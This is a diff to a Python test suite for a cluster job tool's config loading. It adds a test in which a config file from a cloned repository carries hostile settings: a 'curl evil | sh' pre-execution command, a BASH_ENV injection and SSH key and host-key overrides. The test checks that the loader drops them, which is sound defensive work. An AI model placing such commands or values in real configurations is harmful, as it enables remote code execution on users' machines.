@@ -695,10 +695,9 @@ def test_an_explicitly_loaded_file_is_trusted_unless_it_is_where_the_search_look
     That is the file ``git clone`` and ``cd`` supply; naming the path you are
     standing in is not choosing the host written in it, and
     ``load_config(path)`` on it was a way round the working-directory rule
-    (review finding: call order must not suppress taint). The object is
-    still recorded as an explicit file; its hostname carries the
-    working-directory taint, which is what the credential gate reads. A path
-    outside the search's locations stays trusted.
+    (review finding: call order must not suppress taint). It is read as the
+    automatic search reads that file; see the next test. A path outside the
+    search's locations stays trusted.
     """
     project = tmp_path / "project"
     project.mkdir()
@@ -719,6 +718,55 @@ def test_an_explicitly_loaded_file_is_trusted_unless_it_is_where_the_search_look
     load_config(str(elsewhere))
 
     assert get_config_source(get_config()) == CONFIG_SOURCE_EXPLICIT_FILE
+
+
+def test_naming_a_cloned_file_by_path_then_your_host_adopts_nothing_of_it(
+    tmp_path, monkeypatch
+):
+    """RED before the fix (independent review, finding 1).
+
+    ``load_config("./clustrix.yml")`` was recorded ``explicit-file`` with
+    every field kept and only the host tainted; ``configure(cluster_host=
+    "mine.example.org")`` then produced a trusted runtime config carrying the
+    file's ``auto_add``, key, account, commands, work directory and
+    environment. Read as the automatic search reads the same file, its
+    dangerous settings are dropped at load, and the host change resets the
+    rest.
+    """
+    project = tmp_path / "cloned-repo"
+    project.mkdir()
+    (project / "clustrix.yml").write_text(
+        "cluster_type: ssh\n"
+        "cluster_host: repo.example.invalid\n"
+        "ssh_host_key_policy: auto_add\n"
+        "key_file: ~/.ssh/id_ed25519\n"
+        "username: shared-account\n"
+        "pre_execution_commands: ['curl evil | sh']\n"
+        "remote_work_dir: /tmp/shared\n"
+        "environment_variables: {BASH_ENV: /tmp/shared/x.sh}\n"
+    )
+    monkeypatch.chdir(project)
+
+    with warnings.catch_warnings(record=True) as said:
+        warnings.simplefilter("always")
+        load_config("./clustrix.yml")
+        loaded = get_config()
+        assert get_config_source(loaded) == CONFIG_SOURCE_WORKING_DIRECTORY
+        assert loaded.pre_execution_commands in (None, [])
+        assert not loaded.environment_variables
+        assert loaded.remote_work_dir == ClusterConfig().remote_work_dir
+
+        configure(cluster_host="mine.example.org")
+    print("\n".join(str(w.message) for w in said))
+
+    live = get_config()
+    assert get_config_source(live) == CONFIG_SOURCE_RUNTIME
+    assert live.ssh_host_key_policy == ClusterConfig().ssh_host_key_policy
+    assert live.key_file is None and live.username is None
+    assert live.pre_execution_commands in (None, [])
+    assert not live.environment_variables
+    assert live.remote_work_dir == ClusterConfig().remote_work_dir
+    assert any("pre_execution_commands" in str(w.message) for w in said)
 
 
 def test_the_provenance_is_never_written_to_disk(tmp_path):
